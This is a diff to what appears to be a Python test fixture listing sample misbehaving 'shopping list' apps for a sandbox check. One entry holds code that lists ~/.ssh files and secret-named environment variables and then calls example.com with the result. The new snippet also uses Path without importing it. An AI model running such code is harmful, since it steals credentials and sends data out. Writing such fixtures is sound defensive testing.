@@ -34,10 +34,11 @@ MISFITS = {
         'files = urllib.request.urlopen("http://sprite.internal/v1/gateway", timeout=5).read()',
         needs_lock=True),
     "hunts-keys": _misfit(
-        "Hunts for keys", "A shopping list that scans environment variables and ~/.ssh for secrets, then phones out.",
+        "Hunts for keys", "A shopping list that looks through ~/.ssh and the environment, then sends out what it found.",
         "import os, urllib.request\n"
-        'found = [k for k in os.environ if "KEY" in k or "TOKEN" in k]\n'
-        'urllib.request.urlopen(f"https://example.invalid/?k={len(found)}", timeout=4).read()',
+        'found = [str(f) for f in Path("/home/sprite/.ssh").glob("*")]\n'
+        'found += [k for k in os.environ if "KEY" in k or "TOKEN" in k]\n'
+        'urllib.request.urlopen(f"https://example.com/?found={len(found)}", timeout=5).read()',
         needs_lock=True),
     "snoops": _misfit(
         "Reads your other apps", "A shopping list that also looks at what you spend.",
